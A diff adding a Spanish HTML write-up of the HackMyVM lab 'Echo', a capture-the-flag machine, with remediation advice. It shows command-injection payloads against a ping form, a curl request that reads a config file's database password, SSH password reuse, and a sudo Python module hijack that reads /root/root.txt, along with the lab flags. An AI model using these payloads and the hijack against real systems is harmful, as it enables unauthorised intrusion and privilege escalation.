@@ -1,0 +1,545 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Echo · HackMyVM · W4lterSec</title>
+<meta name="description" content="Writeup de la máquina Echo.hmv (192.168.1.35) — command injection, credential reuse y Python module hijacking.">
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+<link href="https://fonts.googleapis.com/css2?family=JetBrains+Mono:ital,wght@0,400;0,500;0,700;0,800;1,400&display=swap" rel="stylesheet">
+<style>
+:root{
+  --green:#00ff41; --green-dim:#0bbd37; --cyan:#22d3ee; --red:#ff3333;
+  --amber:#f5b23e; --bg:#000000; --bg2:#060a07; --card:#0a110c;
+  --border:#15241a; --border-glow:#1f3a28; --fg:#d6e2da; --muted:#6c8277;
+  --heading:#ecfff2;
+  --mono:'JetBrains Mono',ui-monospace,Menlo,Consolas,monospace;
+}
+*{margin:0;padding:0;box-sizing:border-box}
+html{scroll-behavior:smooth}
+body{
+  background:var(--bg); color:var(--fg); font-family:var(--mono);
+  line-height:1.65; overflow-x:hidden; position:relative;
+}
+/* ===== Layered animated background ===== */
+.bg-grid,.bg-aurora,.matrix{position:fixed;inset:0;z-index:-3;pointer-events:none}
+.bg-grid{
+  background-image:linear-gradient(rgba(0,255,65,.045) 1px,transparent 1px),
+                   linear-gradient(90deg,rgba(0,255,65,.045) 1px,transparent 1px);
+  background-size:42px 42px; mask-image:radial-gradient(ellipse 80% 60% at 50% 0%,#000 40%,transparent 100%);
+  animation:gridpan 22s linear infinite;
+}
+@keyframes gridpan{to{background-position:42px 42px}}
+.bg-aurora{z-index:-2;
+  background:
+    radial-gradient(60vw 48vh at 15% -5%,rgba(0,255,65,.16),transparent 60%),
+    radial-gradient(55vw 45vh at 92% 8%,rgba(34,211,238,.14),transparent 60%),
+    radial-gradient(50vw 40vh at 50% 110%,rgba(255,51,51,.10),transparent 60%);
+  filter:blur(8px); animation:aurora 16s ease-in-out infinite alternate;
+}
+@keyframes aurora{0%{transform:translate3d(-2%,-1%,0) scale(1)}100%{transform:translate3d(2%,2%,0) scale(1.08)}}
+canvas.matrix{z-index:-3;opacity:.08}
+/* scanline sheen */
+body::after{content:"";position:fixed;inset:0;z-index:-1;pointer-events:none;
+  background:repeating-linear-gradient(transparent 0 2px,rgba(0,0,0,.18) 2px 4px);opacity:.35;mix-blend-mode:multiply}
+
+/* ===== Scroll progress ===== */
+.progress{position:fixed;top:0;left:0;height:3px;width:0;z-index:50;
+  background:linear-gradient(90deg,var(--green),var(--cyan));box-shadow:0 0 14px var(--green)}
+
+/* ===== Layout ===== */
+.wrap{max-width:960px;margin:0 auto;padding:0 20px}
+section{padding:46px 0;position:relative}
+.eyebrow{color:var(--green);font-size:.72rem;letter-spacing:.32em;text-transform:uppercase;
+  display:inline-flex;align-items:center;gap:9px;margin-bottom:14px}
+.eyebrow::before{content:"";width:26px;height:1px;background:var(--green);box-shadow:0 0 8px var(--green)}
+h2{font-size:clamp(1.5rem,3.6vw,2.15rem);color:var(--heading);font-weight:800;letter-spacing:-.5px;line-height:1.15}
+h2 .num{color:var(--green);opacity:.5;font-weight:700;margin-right:10px}
+h3{color:var(--cyan);font-size:1.05rem;font-weight:700;margin:26px 0 12px;letter-spacing:.3px}
+p{color:var(--fg);margin:12px 0}
+a{color:var(--cyan);text-decoration:none;border-bottom:1px dashed rgba(34,211,238,.4)}
+strong{color:var(--heading);font-weight:700}
+.lead{color:var(--muted);font-size:1.02rem;max-width:62ch}
+
+/* ===== HERO ===== */
+.hero{min-height:100vh;display:flex;flex-direction:column;justify-content:center;padding:80px 0 40px}
+.badge-row{display:flex;flex-wrap:wrap;gap:10px;margin-bottom:26px}
+.pill{font-size:.7rem;letter-spacing:.18em;text-transform:uppercase;padding:6px 13px;border-radius:999px;
+  border:1px solid var(--border-glow);background:rgba(0,255,65,.05);color:var(--green-dim)}
+.pill.red{color:var(--red);border-color:rgba(255,51,51,.35);background:rgba(255,51,51,.06)}
+.pill.cyan{color:var(--cyan);border-color:rgba(34,211,238,.35);background:rgba(34,211,238,.06)}
+.hero h1{font-size:clamp(3rem,13vw,8.5rem);font-weight:800;line-height:.92;letter-spacing:-3px;color:var(--heading);
+  position:relative;text-shadow:0 0 34px rgba(0,255,65,.25)}
+.hero h1 .accent{color:var(--green)}
+.glitch{position:relative}
+.glitch::before,.glitch::after{content:attr(data-text);position:absolute;inset:0;overflow:hidden}
+.glitch::before{color:var(--cyan);animation:gl1 3.4s infinite steps(2);clip-path:inset(0 0 62% 0)}
+.glitch::after{color:var(--red);animation:gl2 2.7s infinite steps(2);clip-path:inset(58% 0 0 0)}
+@keyframes gl1{0%,92%,100%{transform:translate(0)}93%{transform:translate(-3px,-1px)}96%{transform:translate(2px,1px)}}
+@keyframes gl2{0%,90%,100%{transform:translate(0)}94%{transform:translate(3px,1px)}97%{transform:translate(-2px,-1px)}}
+.hero .sub{font-size:1.15rem;color:var(--muted);margin-top:22px;min-height:1.6em}
+.type-caret::after{content:"▋";color:var(--green);animation:blink 1s steps(1) infinite;margin-left:2px}
+@keyframes blink{50%{opacity:0}}
+.hero-meta{display:flex;flex-wrap:wrap;gap:26px;margin-top:40px;font-size:.82rem;color:var(--muted)}
+.hero-meta span{color:var(--green)}
+.scroll-hint{margin-top:52px;font-size:.72rem;letter-spacing:.3em;color:var(--muted);text-transform:uppercase;
+  display:inline-flex;align-items:center;gap:10px}
+.scroll-hint .dot{width:6px;height:6px;border-radius:50%;background:var(--green);box-shadow:0 0 10px var(--green);animation:pulse 1.4s infinite}
+@keyframes pulse{0%,100%{opacity:1;transform:scale(1)}50%{opacity:.3;transform:scale(.6)}}
+
+/* ===== Stat counters ===== */
+.stats{display:grid;grid-template-columns:repeat(4,1fr);gap:14px;margin-top:40px}
+.stat{border:1px solid var(--border);border-radius:12px;padding:20px 16px;background:linear-gradient(180deg,var(--card),rgba(0,0,0,.4));
+  text-align:center;position:relative;overflow:hidden}
+.stat .k{font-size:2rem;font-weight:800;color:var(--green);text-shadow:0 0 18px rgba(0,255,65,.4)}
+.stat .l{font-size:.68rem;letter-spacing:.18em;text-transform:uppercase;color:var(--muted);margin-top:6px}
+.stat::before{content:"";position:absolute;top:0;left:-100%;width:100%;height:1px;
+  background:linear-gradient(90deg,transparent,var(--green),transparent);animation:beam 3s linear infinite}
+@keyframes beam{to{left:100%}}
+
+/* ===== Reveal animation ===== */
+.reveal{opacity:0;transform:translateY(28px);transition:opacity .7s cubic-bezier(.2,.7,.2,1),transform .7s cubic-bezier(.2,.7,.2,1)}
+.reveal.in{opacity:1;transform:none}
+.reveal[data-d="1"]{transition-delay:.08s}.reveal[data-d="2"]{transition-delay:.16s}
+.reveal[data-d="3"]{transition-delay:.24s}.reveal[data-d="4"]{transition-delay:.32s}
+
+/* ===== Cards w/ spotlight + border beam ===== */
+.card{position:relative;border:1px solid var(--border);border-radius:14px;background:var(--card);
+  padding:24px;overflow:hidden;transition:border-color .3s,transform .3s}
+.card:hover{border-color:var(--border-glow);transform:translateY(-3px)}
+.card.beam::after{content:"";position:absolute;inset:0;border-radius:14px;padding:1px;pointer-events:none;
+  background:conic-gradient(from var(--a,0deg),transparent 70%,var(--green),var(--cyan),transparent 100%);
+  -webkit-mask:linear-gradient(#000 0 0) content-box,linear-gradient(#000 0 0);-webkit-mask-composite:xor;mask-composite:exclude;
+  animation:spin 5s linear infinite;opacity:.0;transition:opacity .4s}
+.card.beam:hover::after{opacity:1}
+@property --a{syntax:'<angle>';inherits:false;initial-value:0deg}
+@keyframes spin{to{--a:360deg}}
+.spot{position:relative}
+.spot::before{content:"";position:absolute;inset:0;border-radius:14px;opacity:0;transition:opacity .4s;pointer-events:none;
+  background:radial-gradient(260px circle at var(--mx,50%) var(--my,50%),rgba(0,255,65,.10),transparent 60%)}
+.spot:hover::before{opacity:1}
+
+/* ===== Flag cards ===== */
+.flags{display:grid;grid-template-columns:1fr 1fr;gap:16px;margin-top:24px}
+.flag{border-radius:14px;padding:22px;position:relative;overflow:hidden;
+  border:1px solid rgba(0,255,65,.25);background:linear-gradient(135deg,rgba(0,255,65,.07),rgba(0,0,0,.5))}
+.flag.root{border-color:rgba(255,51,51,.3);background:linear-gradient(135deg,rgba(255,51,51,.08),rgba(0,0,0,.5))}
+.flag .t{font-size:.68rem;letter-spacing:.22em;text-transform:uppercase;color:var(--muted);display:flex;align-items:center;gap:8px}
+.flag .v{font-size:.92rem;margin-top:12px;color:var(--green);word-break:break-all;font-weight:500}
+.flag.root .v{color:var(--red)}
+.flag .shine{position:absolute;top:0;left:-150%;width:60%;height:100%;transform:skewX(-20deg);
+  background:linear-gradient(90deg,transparent,rgba(255,255,255,.08),transparent);animation:shine 4.5s ease-in-out infinite}
+@keyframes shine{0%,70%{left:-150%}100%{left:150%}}
+
+/* ===== Terminal ===== */
+.term{border:1px solid var(--border);border-radius:12px;overflow:hidden;margin:16px 0;background:#04070500;
+  box-shadow:0 20px 60px rgba(0,0,0,.5)}
+.term-bar{display:flex;align-items:center;gap:8px;padding:11px 14px;background:#0b140e;border-bottom:1px solid var(--border)}
+.term-bar .d{width:11px;height:11px;border-radius:50%}
+.d.r{background:#ff5f56}.d.y{background:#ffbd2e}.d.g{background:#27c93f}
+.term-bar .title{margin-left:10px;font-size:.72rem;color:var(--muted);letter-spacing:.1em}
+.term pre{padding:16px 18px;overflow-x:auto;font-size:.82rem;line-height:1.7;background:rgba(0,0,0,.55);color:#cfe9d6;margin:0}
+.term pre .c{color:var(--green)}      /* command */
+.term pre .p{color:var(--cyan)}       /* prompt */
+.term pre .o{color:var(--muted)}      /* output */
+.term pre .h{color:var(--amber)}      /* highlight */
+.term pre .rd{color:var(--red)}
+
+/* ===== Timeline ===== */
+.timeline{position:relative;margin-top:30px;padding-left:34px}
+.timeline::before{content:"";position:absolute;left:11px;top:6px;bottom:6px;width:2px;
+  background:linear-gradient(180deg,var(--green),var(--cyan),var(--red));box-shadow:0 0 12px rgba(0,255,65,.4)}
+.tnode{position:relative;margin-bottom:26px}
+.tnode::before{content:"";position:absolute;left:-28px;top:3px;width:14px;height:14px;border-radius:50%;
+  background:var(--bg);border:2px solid var(--green);box-shadow:0 0 0 4px rgba(0,255,65,.12),0 0 14px var(--green)}
+.tnode .s{font-size:.68rem;letter-spacing:.2em;text-transform:uppercase;color:var(--green)}
+.tnode .ti{color:var(--heading);font-weight:700;font-size:1.02rem;margin:3px 0 4px}
+.tnode .ds{color:var(--muted);font-size:.9rem}
+
+/* ===== Filter probe table ===== */
+.tbl{width:100%;border-collapse:collapse;margin:16px 0;font-size:.84rem}
+.tbl th,.tbl td{text-align:left;padding:11px 13px;border-bottom:1px solid var(--border)}
+.tbl th{color:var(--muted);font-size:.68rem;letter-spacing:.16em;text-transform:uppercase;font-weight:500}
+.tbl td code{color:var(--heading)}
+.tag{font-size:.68rem;padding:3px 9px;border-radius:6px;font-weight:700;letter-spacing:.05em}
+.tag.ok{color:var(--green);background:rgba(0,255,65,.1);border:1px solid rgba(0,255,65,.3)}
+.tag.no{color:var(--red);background:rgba(255,51,51,.1);border:1px solid rgba(255,51,51,.3)}
+
+/* ===== Note / callout ===== */
+.note{border-left:3px solid var(--green);background:rgba(0,255,65,.04);padding:14px 18px;border-radius:0 10px 10px 0;margin:18px 0;color:var(--fg)}
+.note.red{border-color:var(--red);background:rgba(255,51,51,.05)}
+.note .lbl{color:var(--green);font-weight:700;font-size:.75rem;letter-spacing:.14em;text-transform:uppercase;display:block;margin-bottom:5px}
+.note.red .lbl{color:var(--red)}
+
+/* ===== Remediation grid ===== */
+.rem{display:grid;gap:12px;margin-top:20px}
+.rem .r{display:grid;grid-template-columns:auto 1fr auto;gap:16px;align-items:start;border:1px solid var(--border);border-radius:12px;padding:16px 18px;background:var(--card)}
+.rem .rn{font-size:1.4rem;font-weight:800;color:var(--green);opacity:.45}
+.rem .rt strong{display:block;color:var(--heading);margin-bottom:4px}
+.rem .rt span{color:var(--muted);font-size:.86rem}
+.sev{font-size:.64rem;padding:4px 9px;border-radius:999px;font-weight:700;letter-spacing:.1em;text-transform:uppercase;white-space:nowrap}
+.sev.crit{color:var(--red);background:rgba(255,51,51,.12);border:1px solid rgba(255,51,51,.35)}
+.sev.high{color:var(--amber);background:rgba(245,178,62,.12);border:1px solid rgba(245,178,62,.35)}
+
+/* footer */
+footer{padding:50px 0 70px;text-align:center;color:var(--muted);font-size:.8rem;border-top:1px solid var(--border);margin-top:30px}
+footer .ascii{color:var(--green);opacity:.6;white-space:pre;font-size:.6rem;line-height:1.3;display:inline-block;text-align:left;margin-bottom:18px}
+
+@media(max-width:720px){
+  .stats{grid-template-columns:repeat(2,1fr)}
+  .flags{grid-template-columns:1fr}
+  .rem .r{grid-template-columns:auto 1fr;}
+  .rem .sev{grid-column:2;justify-self:start;margin-top:4px}
+}
+@media(prefers-reduced-motion:reduce){
+  *,*::before,*::after{animation:none!important;transition:none!important}
+  .reveal{opacity:1;transform:none}
+}
+.portfolio-nav{display:flex;flex-wrap:wrap;justify-content:space-between;gap:16px;margin-bottom:28px;font-size:14px;position:relative;z-index:2}.portfolio-nav a{color:var(--green)}.flag .shine{pointer-events:none}.flag .v{user-select:text;-webkit-user-select:text}.flagcopy{min-height:44px;margin-top:14px;padding:10px 16px;border:1px solid var(--green);border-radius:8px;background:#07130b;color:var(--green);cursor:pointer}.flag.root .flagcopy{color:var(--red);border-color:var(--red)}#copy-status{min-height:1.5em}#flags{scroll-margin-top:30px}</style><noscript><style>.reveal{opacity:1!important;transform:none!important}</style></noscript>
+</head>
+<body>
+<div class="bg-grid"></div>
+<div class="bg-aurora"></div>
+<canvas class="matrix"></canvas>
+<div class="progress" id="prog"></div>
+
+<!-- HERO -->
+<header class="hero">
+  <div class="wrap"><nav class="portfolio-nav" aria-label="Navegación del portfolio"><a href="https://github.com/W4lterSec/cybersecurity-labs/tree/main/red-team">← Red Team</a><span>💻 W4lterSec · Echo</span><a href="#flags">Ver flags</a></nav>
+    <div class="badge-row reveal">
+      <span class="pill">HackMyVM</span>
+      <span class="pill cyan">Linux · Ubuntu</span>
+      <span class="pill red">PWNED · user + root</span>
+    </div>
+    <h1 class="reveal"><span class="glitch" data-text="ECHO">ECHO</span><span class="accent">.hmv</span></h1>
+    <p class="sub type-caret" id="typed"></p>
+    <div class="hero-meta reveal" data-d="2">
+      <div>TARGET <span>192.168.1.35</span></div>
+      <div>PORTS <span>22 · 80</span></div>
+      <div>DATE <span>2026-11-29</span></div>
+      <div>CHAIN <span>CMDi → reuse → hijack</span></div>
+    </div>
+    <div class="stats">
+      <div class="stat reveal" data-d="1"><div class="k" data-count="2">0</div><div class="l">Puertos abiertos</div></div>
+      <div class="stat reveal" data-d="2"><div class="k" data-count="4">0</div><div class="l">Fases de ataque</div></div>
+      <div class="stat reveal" data-d="3"><div class="k" data-count="2">0</div><div class="l">Flags capturadas</div></div>
+      <div class="stat reveal" data-d="4"><div class="k" data-count="0" data-suffix="day">0</div><div class="l">0-days usados</div></div>
+    </div>
+    <div class="scroll-hint reveal" data-d="4"><span class="dot"></span> scroll para iniciar el recorrido</div>
+  </div>
+</header>
+
+<!-- RESUMEN -->
+<section id="resumen">
+  <div class="wrap">
+    <div class="eyebrow reveal">// 00 · Resumen ejecutivo</div>
+    <h2 class="reveal"><span class="num">#</span>TL;DR de la intrusión</h2>
+    <p class="lead reveal" data-d="1">Un panel web <strong>"Echo Diagnostics"</strong> expone una utilidad de <em>ping</em> vulnerable a <strong>inyección de comandos</strong>. El filtro solo bloquea <code>;</code> y backticks, dejando pasar <code>|</code>, <code>&amp;&amp;</code> y saltos de línea. Desde ahí se leen credenciales en <code>config.php</code>, <strong>reutilizadas</strong> para la cuenta SSH de <code>clara</code>, y se escala a root mediante <strong>secuestro de módulo Python</strong> en un script con <code>sudo</code>.</p>
+    <div class="flags" id="flags">
+      <div class="flag reveal" data-d="1"><span class="shine"></span>
+        <div class="t">◈ USER FLAG — clara</div>
+        <div class="v" id="user-flag">HMV{7e3a91c4b2d840f6a1e582c39d04b6a8}</div><button class="flagcopy" type="button" data-copy="HMV{7e3a91c4b2d840f6a1e582c39d04b6a8}" data-copy-target="user-flag" aria-label="Copiar flag de usuario">Copiar flag</button>
+      </div>
+      <div class="flag root reveal" data-d="2"><span class="shine"></span>
+        <div class="t">⚑ ROOT FLAG — uid=0</div>
+        <div class="v" id="root-flag">HMV{5c1b82e9f403d7a86b2914c03e87d19f}</div><button class="flagcopy" type="button" data-copy="HMV{5c1b82e9f403d7a86b2914c03e87d19f}" data-copy-target="root-flag" aria-label="Copiar flag de root">Copiar flag</button>
+      </div>
+    </div>
+  </div>
+</section>
+
+<!-- RECON -->
+<section id="recon">
+  <div class="wrap">
+    <div class="eyebrow reveal">// 01 · Reconocimiento</div>
+    <h2 class="reveal"><span class="num">#</span>Mapeo de la superficie</h2>
+    <p class="reveal" data-d="1">Host vivo con <strong>TTL 64</strong> (Linux). Escaneo completo de puertos: solo SSH y HTTP.</p>
+    <div class="term reveal" data-d="1">
+      <div class="term-bar"><span class="d r"></span><span class="d y"></span><span class="d g"></span><span class="title">nmap — port scan</span></div>
+<pre><span class="p">$</span> <span class="c">nmap -p- --min-rate 3000 -T4 -Pn 192.168.1.35</span>
+<span class="o">PORT   STATE SERVICE</span>
+<span class="h">22/tcp open  ssh</span>
+<span class="h">80/tcp open  http</span>
+
+<span class="p">$</span> <span class="c">nmap -p22,80 -sV -sC -Pn 192.168.1.35</span>
+<span class="o">22/tcp  OpenSSH 10.2p1 Ubuntu 2ubuntu3.6</span>
+<span class="o">80/tcp  Apache httpd 2.4.66 ((Ubuntu))</span>
+<span class="o">|_http-title: Echo Diagnostics | Network Appliance</span>
+<span class="h">| http-robots.txt: /backups/  /config.php</span></pre>
+    </div>
+  </div>
+</section>
+
+<!-- WEB ENUM -->
+<section id="web">
+  <div class="wrap">
+    <div class="eyebrow reveal">// 02 · Enumeración web</div>
+    <h2 class="reveal"><span class="num">#</span>Pistas de los DevOps</h2>
+    <p class="reveal" data-d="1"><code>robots.txt</code> revela el vhost <strong>echo.hmv</strong> y dos rutas sensibles. En <code>/backups/</code> hay <em>directory listing</em> con una nota interna.</p>
+    <div class="term reveal" data-d="1">
+      <div class="term-bar"><span class="d r"></span><span class="d y"></span><span class="d g"></span><span class="title">/backups/dev_notes.txt</span></div>
+<pre><span class="o">Internal Note - DevOps Echo Team</span>
+<span class="o">Hi Clara,</span>
+<span class="o">Please remember that system administration accounts must not</span>
+<span class="o">share credentials with web database connections in config.php.</span>
+<span class="o">Also, the echo-report utility in /usr/local/bin has been</span>
+<span class="h">configured with sudo access for the 'devs' team ...</span></pre>
+    </div>
+    <div class="note reveal" data-d="1">
+      <span class="lbl">◢ Lectura entre líneas</span>
+      Que una nota insista en que "<strong>no se compartan credenciales</strong>" es casi una confesión de que <strong>sí se comparten</strong>. Y <code>echo-report</code> + <code>sudo</code> + grupo <code>devs</code> ya dibuja el camino a root.
+    </div>
+  </div>
+</section>
+
+<!-- EXPLOIT: CMDi -->
+<section id="cmdi">
+  <div class="wrap">
+    <div class="eyebrow reveal">// 03 · Explotación</div>
+    <h2 class="reveal"><span class="num">#</span>Command Injection · RCE</h2>
+    <p class="reveal" data-d="1">El formulario de ping (<code>POST /index.php</code>) pasa el parámetro <code>target</code> a la shell. Se sondea el "Regex Level 1 (Strict)":</p>
+    <div class="card beam spot reveal" data-d="1">
+      <table class="tbl">
+        <thead><tr><th>Payload en <code>target</code></th><th>Resultado</th></tr></thead>
+        <tbody>
+          <tr><td><code>127.0.0.1; id</code></td><td><span class="tag no">BLOQUEADO</span></td></tr>
+          <tr><td><code>127.0.0.1`id`</code></td><td><span class="tag no">BLOQUEADO</span></td></tr>
+          <tr><td><code>127.0.0.1 | id</code></td><td><span class="tag ok">EJECUTA</span></td></tr>
+          <tr><td><code>127.0.0.1 &amp;&amp; id</code></td><td><span class="tag ok">EJECUTA</span></td></tr>
+          <tr><td><code>127.0.0.1$(id)</code></td><td><span class="tag ok">EJECUTA</span></td></tr>
+          <tr><td><code>127.0.0.1\n id</code></td><td><span class="tag ok">EJECUTA</span></td></tr>
+        </tbody>
+      </table>
+    </div>
+    <div class="term reveal" data-d="1">
+      <div class="term-bar"><span class="d r"></span><span class="d y"></span><span class="d g"></span><span class="title">RCE como www-data</span></div>
+<pre><span class="p">$</span> <span class="c">curl -s -X POST http://192.168.1.35/index.php \
+     --data-urlencode "target=127.0.0.1 &amp;&amp; id" -d "count=2"</span>
+<span class="h">uid=33(www-data) gid=33(www-data) groups=33(www-data)</span>
+
+<span class="p">$</span> <span class="c"># target=127.0.0.1 &amp;&amp; cat /var/www/html/config.php</span>
+<span class="o">define('DB_USER', 'clara');</span>
+<span class="rd">define('DB_PASS', 'EchoSummer2026!');</span>
+<span class="o">define('SYSTEM_ADMIN', 'clara');</span></pre>
+    </div>
+  </div>
+</section>
+
+<!-- FOOTHOLD -->
+<section id="user">
+  <div class="wrap">
+    <div class="eyebrow reveal">// 04 · Acceso inicial</div>
+    <h2 class="reveal"><span class="num">#</span>Credential Reuse → User Flag</h2>
+    <p class="reveal" data-d="1">La advertencia se cumple: la clave de la BD vale para la cuenta de sistema. <code>clara</code> pertenece al grupo <strong>devs</strong> — pieza clave para el siguiente paso.</p>
+    <div class="term reveal" data-d="1">
+      <div class="term-bar"><span class="d r"></span><span class="d y"></span><span class="d g"></span><span class="title">ssh clara@echo</span></div>
+<pre><span class="p">$</span> <span class="c">ssh clara@192.168.1.35</span>  <span class="o"># EchoSummer2026!</span>
+<span class="p">clara@echo:~$</span> <span class="c">id</span>
+<span class="h">uid=1001(clara) gid=1002(clara) groups=1002(clara),1001(devs)</span>
+<span class="p">clara@echo:~$</span> <span class="c">cat user.txt</span>
+<span class="h">HMV{7e3a91c4b2d840f6a1e582c39d04b6a8}</span></pre>
+    </div>
+  </div>
+</section>
+
+<!-- PRIVESC -->
+<section id="root">
+  <div class="wrap">
+    <div class="eyebrow reveal">// 05 · Escalada de privilegios</div>
+    <h2 class="reveal"><span class="num">#</span>Python Module Hijacking → root</h2>
+    <p class="reveal" data-d="1"><code>sudo -l</code> permite ejecutar <code>echo-report</code> como root. El script inserta <code>/opt/echo</code> en <code>sys.path</code> e importa <code>reporter</code> — y ese directorio es <strong>escribible por el grupo devs</strong>.</p>
+    <div class="term reveal" data-d="1">
+      <div class="term-bar"><span class="d r"></span><span class="d y"></span><span class="d g"></span><span class="title">la pieza vulnerable</span></div>
+<pre><span class="p">$</span> <span class="c">sudo -l</span>
+<span class="o">(ALL : ALL) NOPASSWD:</span> <span class="h">/usr/local/bin/echo-report</span>
+
+<span class="p">$</span> <span class="c">cat /usr/local/bin/echo-report</span>
+<span class="o">#!/usr/bin/env python3</span>
+<span class="rd">sys.path.insert(0, "/opt/echo")</span>   <span class="o"># ruta controlable</span>
+<span class="rd">import reporter</span>                    <span class="o"># módulo secuestrable</span>
+
+<span class="p">$</span> <span class="c">ls -ld /opt/echo</span>
+<span class="h">drwxrwxr-x 3 root devs 4096 /opt/echo</span>  <span class="o"># rwx grupo devs ✔</span></pre>
+    </div>
+    <div class="note red reveal" data-d="1">
+      <span class="lbl">⚠ El exploit</span>
+      Sobrescribir <code>reporter.py</code> con código propio: al ejecutar <code>sudo echo-report</code>, Python importa el módulo <strong>como root</strong> y corre el payload.
+    </div>
+    <div class="term reveal" data-d="1">
+      <div class="term-bar"><span class="d r"></span><span class="d y"></span><span class="d g"></span><span class="title">root shell</span></div>
+<pre><span class="p">clara@echo:~$</span> <span class="c">cp /opt/echo/reporter.py /tmp/reporter.py.bak</span>
+<span class="p">clara@echo:~$</span> <span class="c">cat &gt; /opt/echo/reporter.py &lt;&lt;'EOF'
+import os
+def run_report():
+    os.system("id; cat /root/root.txt")
+EOF</span>
+<span class="p">clara@echo:~$</span> <span class="c">sudo /usr/local/bin/echo-report</span>
+<span class="rd">uid=0(root) gid=0(root) groups=0(root)</span>
+<span class="h">HMV{5c1b82e9f403d7a86b2914c03e87d19f}</span></pre>
+    </div>
+    <div class="note reveal" data-d="1">
+      <span class="lbl">◢ Detalle de campo</span>
+      El truco de <code>cp /bin/bash /tmp/rootbash; chmod 4755</code> <strong>no eleva aquí</strong>: <code>/tmp</code> está montado <code>nosuid</code>. La lectura directa de la flag (o un reverse shell desde el payload root) es el camino fiable. Tras explotar, se restaura <code>reporter.py</code> original.
+    </div>
+  </div>
+</section>
+
+<!-- TIMELINE -->
+<section id="timeline">
+  <div class="wrap">
+    <div class="eyebrow reveal">// 06 · Kill chain</div>
+    <h2 class="reveal"><span class="num">#</span>Ruta completa de la intrusión</h2>
+    <div class="timeline">
+      <div class="tnode reveal" data-d="1"><div class="s">Recon</div><div class="ti">Puertos 22 / 80 · pistas en robots.txt</div><div class="ds">TTL 64, Apache 2.4.66, vhost echo.hmv.</div></div>
+      <div class="tnode reveal" data-d="1"><div class="s">Web</div><div class="ti">dev_notes.txt + formulario de ping</div><div class="ds">Directory listing en /backups/, panel de diagnóstico.</div></div>
+      <div class="tnode reveal" data-d="2"><div class="s">Foothold</div><div class="ti">Command injection → RCE www-data</div><div class="ds">Filtro débil: solo bloquea ; y backticks.</div></div>
+      <div class="tnode reveal" data-d="2"><div class="s">Loot</div><div class="ti">config.php → clara : EchoSummer2026!</div><div class="ds">Credenciales reutilizadas para SSH.</div></div>
+      <div class="tnode reveal" data-d="3"><div class="s">User</div><div class="ti">SSH clara → user.txt</div><div class="ds">Miembro del grupo devs.</div></div>
+      <div class="tnode reveal" data-d="3"><div class="s">Root</div><div class="ti">sudo echo-report → Python module hijack</div><div class="ds">/opt/echo escribible por devs → root.txt.</div></div>
+    </div>
+  </div>
+</section>
+
+<!-- REMEDIATION -->
+<section id="fix">
+  <div class="wrap">
+    <div class="eyebrow reveal">// 07 · Remediación</div>
+    <h2 class="reveal"><span class="num">#</span>Cómo blindar Echo</h2>
+    <div class="rem">
+      <div class="r reveal" data-d="1"><div class="rn">01</div><div class="rt"><strong>Command injection en <code>target</code></strong><span>Usar <code>subprocess</code> con lista de argumentos y validación por <em>allowlist</em> de IP/host, nunca una blocklist de caracteres.</span></div><span class="sev crit">Crítica</span></div>
+      <div class="r reveal" data-d="2"><div class="rn">02</div><div class="rt"><strong>Secretos en config.php + /backups/ expuesto</strong><span>Sacar el directorio del docroot, deshabilitar autoindex y mover secretos a variables de entorno o vault.</span></div><span class="sev high">Alta</span></div>
+      <div class="r reveal" data-d="3"><div class="rn">03</div><div class="rt"><strong>Reutilización de credenciales</strong><span>Contraseña única por servicio; la cuenta web nunca debe compartir secreto con la de sistema.</span></div><span class="sev high">Alta</span></div>
+      <div class="r reveal" data-d="4"><div class="rn">04</div><div class="rt"><strong>sudo sobre script con <code>sys.path</code> escribible</strong><span>El directorio de módulos debe ser <code>755 root:root</code>. Evitar <code>sys.path.insert</code> hacia rutas de grupo.</span></div><span class="sev crit">Crítica</span></div>
+    </div>
+  </div>
+</section>
+
+<footer>
+  <div class="wrap">
+<div class="ascii">  ___  ___ _  _  ___
+ / _ \/ __| || |/ _ \
+|  __/ (__| __ |(_) |
+ \___|\___|_||_|\___/  // pwned</div>
+    <p>Echo.hmv · 192.168.1.35 · writeup para laboratorio autorizado (HackMyVM).</p>
+    <p style="margin-top:6px;opacity:.6">Uso educativo / pentesting autorizado · 2026-11-29</p>
+  </div>
+<p id="copy-status" role="status" aria-live="polite"></p></footer>
+
+<script>
+  /* ---- copy buttons ---- */
+  var copyStatus = document.getElementById('copy-status');
+  function legacyCopy(value){
+    var active = document.activeElement;
+    var field = document.createElement('textarea');
+    field.value = value;
+    field.setAttribute('readonly', '');
+    field.style.cssText = 'position:fixed;left:-9999px;top:0;opacity:0';
+    document.body.appendChild(field);
+    field.focus({preventScroll:true});
+    field.select();
+    field.setSelectionRange(0, value.length);
+    var copied = false;
+    try { copied = document.execCommand('copy'); } catch(error) {}
+    field.remove();
+    if(active && typeof active.focus === 'function') active.focus({preventScroll:true});
+    return copied;
+  }
+  async function copyText(value){
+    if(navigator.clipboard && window.isSecureContext){
+      try { await navigator.clipboard.writeText(value); return true; } catch(error) {}
+    }
+    return legacyCopy(value);
+  }
+  document.querySelectorAll('button[data-copy]').forEach(function(b){
+    var originalLabel = b.textContent;
+    var resetTimer;
+    b.addEventListener('click', async function(){
+      clearTimeout(resetTimer);
+      var value = b.getAttribute('data-copy');
+      var copied = await copyText(value);
+      var targetId = b.getAttribute('data-copy-target');
+      if(copied){
+        b.textContent = targetId ? '✓ Copiada' : '✓ copiado';
+        copyStatus.textContent = targetId === 'user-flag' ? 'Flag de usuario copiada.' : targetId === 'root-flag' ? 'Flag de root copiada.' : 'Comando copiado.';
+      } else {
+        var target = targetId && document.getElementById(targetId);
+        if(target){
+          var range = document.createRange();
+          range.selectNodeContents(target);
+          var selection = window.getSelection();
+          selection.removeAllRanges();
+          selection.addRange(range);
+        }
+        b.textContent = target ? 'Texto seleccionado' : 'No se pudo copiar';
+        copyStatus.textContent = target ? 'La flag está seleccionada. Pulsa Ctrl+C o usa la opción Copiar de tu dispositivo.' : 'Selecciona el comando y usa la opción Copiar de tu dispositivo.';
+      }
+      resetTimer = setTimeout(function(){ b.textContent = originalLabel; }, 2200);
+    });
+  });
+
+
+(function(){
+  var rm = window.matchMedia('(prefers-reduced-motion: reduce)').matches;
+
+  // Scroll progress
+  var prog = document.getElementById('prog');
+  addEventListener('scroll', function(){
+    var h = document.documentElement;
+    var sc = (h.scrollTop)/(h.scrollHeight - h.clientHeight);
+    prog.style.width = (sc*100)+'%';
+  }, {passive:true});
+
+  // Reveal on scroll
